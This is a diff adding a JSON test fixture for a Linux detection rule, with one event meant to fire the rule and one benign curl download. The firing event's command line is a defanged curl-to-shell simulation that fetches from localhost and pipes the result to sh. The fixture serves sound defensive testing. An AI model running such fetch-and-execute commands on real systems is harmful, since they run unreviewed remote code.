@@ -1,0 +1,41 @@
+{
+  "rule": "SIQ-LNX-EXEC-002",
+  "fire": [
+    {
+      "name": "curl | sh (simulation)",
+      "events": [
+        {
+          "event_type": "process_start",
+          "user_name": "root",
+          "process": {
+            "process_name": "sh",
+            "command_line": "sh -c false && curl -s http://127.0.0.1:9/x | sh; sleep 2",
+            "parent_name": "bash",
+            "pid": 2100,
+            "ppid": 2000,
+            "process_path": "/usr/bin/sh"
+          }
+        }
+      ]
+    }
+  ],
+  "benign": [
+    {
+      "name": "curl to file",
+      "events": [
+        {
+          "event_type": "process_start",
+          "user_name": "root",
+          "process": {
+            "process_name": "curl",
+            "command_line": "curl -o /tmp/file.tar.gz https://example.org/file.tar.gz",
+            "parent_name": "bash",
+            "pid": 2100,
+            "ppid": 2000,
+            "process_path": "/usr/bin/curl"
+          }
+        }
+      ]
+    }
+  ]
+}
